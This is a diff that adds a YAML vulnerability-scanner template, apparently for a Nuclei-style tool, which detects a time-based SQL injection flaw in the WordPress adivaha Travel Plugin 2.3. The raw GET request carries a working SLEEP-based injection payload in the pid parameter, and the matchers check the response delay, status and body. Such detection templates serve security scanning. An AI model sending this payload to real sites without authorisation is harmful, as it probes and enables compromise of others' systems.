@@ -1,0 +1,32 @@
+id: wp-adivaha-sqli
+info:
+  name: WordPress adivaha Travel Plugin 2.3 - SQL Injection
+  severity: high
+  tags:
+  - time-based-sqli
+  - sqli
+  - adivaha
+  - wordpress
+  - wp
+  - wp-plugin
+  - vuln
+requests:
+- raw:
+  - '@timeout: 25s
+
+    GET /mobile-app/v3/?pid=''+AND+(SELECT+6398+FROM+(SELECT(SLEEP(7)))zoQK)+AND+''Zbtn''=''Zbtn&isMobile=chatbot HTTP/1.1
+
+    Host: {{Hostname}}
+
+    '
+  matchers-condition: or
+  matchers:
+  - type: dsl
+    dsl:
+    - duration>=7
+    - status_code == 200
+    - contains(body, "adivaha")
+    condition: and
+fingerprint:
+  technologies:
+  - wordpress
